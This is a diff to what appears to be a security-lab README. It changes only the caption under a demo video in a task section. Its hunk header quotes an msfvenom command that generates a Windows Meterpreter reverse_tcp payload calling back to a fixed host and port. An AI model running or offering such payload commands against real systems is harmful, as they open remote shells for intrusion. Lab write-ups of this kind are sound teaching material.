@@ -386,7 +386,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 
 <h1> Task 3: Video </h1>
 
-<p align="center"> <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c"> <img src="https://img.youtube.com/vi/6vIU7ojCW2c/maxresdefault.jpg" alt="Watch the project demo on YouTube" width="800" /> </a> </p> <p align="center"> <strong>▶️ Watch the full demo on YouTube</strong> </p>
+<p align="center"> <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c"> <img src="https://img.youtube.com/vi/6vIU7ojCW2c/maxresdefault.jpg" alt="Watch the project demo on YouTube" width="800" /> </a> </p> <p align="center"> <strong> (May Need to Manually change the video resolution) </strong> </p>
 <h1> Task 3: Questions to Answer </h1>
 
 <h3> Which archive format produced the smallest file? </h3>
